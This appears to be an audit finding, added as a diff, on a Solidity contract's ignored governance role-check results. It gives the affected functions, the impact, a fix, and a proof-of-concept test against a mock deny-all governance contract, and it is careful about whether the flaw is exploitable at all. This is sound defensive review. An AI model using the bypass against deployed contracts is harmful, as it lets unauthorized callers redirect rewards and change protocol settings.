@@ -1,0 +1,98 @@
+## 1. Potential authorization bypass: ignored role-check results
+
+**Location:** `Configurator.sol`, modifiers `onlyRole` (lines **153–156**) and `checkRole` (lines **158–161**).
+
+**Reason:** Both modifiers discard the boolean returned by the governance contract:
+
+```solidity
+GovernanceTimelock.checkOnlyRole(role, msg.sender);
+GovernanceTimelock.checkRole(role, msg.sender);
+```
+
+If these calls return `false` for unauthorized callers instead of reverting, execution continues into the protected function.
+
+**Affected functions:**
+
+| Function | Lines |
+|---|---|
+| `initToken` | 166–169 |
+| `setMintVault` | 177–179 |
+| `setMintVaultMaxSupply` | 187–189 |
+| `setBadCollateralRatio` | 194–198 |
+| `setProtocolRewardsPool` | 205–208 |
+| `setEUSDMiningIncentives` | 215–218 |
+| `setvaultBurnPaused` | 226–228 |
+| `setPremiumTradingEnabled` | 235–237 |
+| `setvaultMintPaused` | 245–247 |
+| `setRedemptionFee` | 254–258 |
+| `setSafeCollateralRatio` | 266–274 |
+| `setBorrowApy` | 281–285 |
+| `setKeeperRatio` | 292–296 |
+| `setTokenMiner` | 303–308 |
+| `setMaxStableRatio` | 314–317 |
+| `setFlashloanFee` | 321–325 |
+| `setProtocolRewardsToken` | 329–331 |
+
+**Impact:** Unauthorized callers could register vaults or miners, redirect protocol rewards to an attacker-controlled contract, pause operations, change financial parameters, and initialize token addresses while unset. Parameter bounds still apply, but do not enforce authorization.
+
+**Important qualification:** The governance implementation is not supplied. If its checking functions always revert on unauthorized access, this bypass is **not exploitable**. The interface alone cannot establish that behavior.
+
+### Proof of concept
+
+This executable-style Solidity test demonstrates the bypass using a governance implementation that returns `false`. **It has not been executed and does not establish the behavior of the deployed governance contract.**
+
+```solidity
+pragma solidity ^0.8.17;
+
+import "./Configurator.sol";
+
+contract DenyAllGovernance is IGovernanceTimelock {
+    function checkRole(bytes32, address)
+        external pure override returns (bool)
+    {
+        return false;
+    }
+
+    function checkOnlyRole(bytes32, address)
+        external pure override returns (bool)
+    {
+        return false;
+    }
+}
+
+contract AccessControlPoC {
+    function testUnauthorizedConfiguration() external {
+        DenyAllGovernance governance = new DenyAllGovernance();
+        Configurator config =
+            new Configurator(address(governance), address(0));
+
+        address attacker = address(this);
+        assert(!config.hasRole(config.DAO(), attacker));
+
+        // DAO-restricted operation succeeds despite denied authorization.
+        config.setMintVault(attacker, true);
+        assert(config.mintVault(attacker));
+
+        // TIMELOCK-restricted operation also succeeds.
+        config.setProtocolRewardsPool(attacker);
+        assert(config.getProtocolRewardsPool() == attacker);
+
+        // ADMIN-restricted operation also succeeds.
+        config.setvaultMintPaused(attacker, true);
+        assert(config.vaultMintPaused(attacker));
+    }
+}
+```
+
+**Fix:** Explicitly enforce both return values:
+
+```solidity
+require(
+    GovernanceTimelock.checkOnlyRole(role, msg.sender),
+    "Unauthorized"
+);
+```
+
+Apply the equivalent `require` to `checkRole`.
+
+No additional access-control vulnerability is established from this file alone. `becomeRedemptionProvider` modifies only the caller’s status; unrestricted reward refresh and distribution are not inherently authorization flaws without evidence that these operations must be privileged.
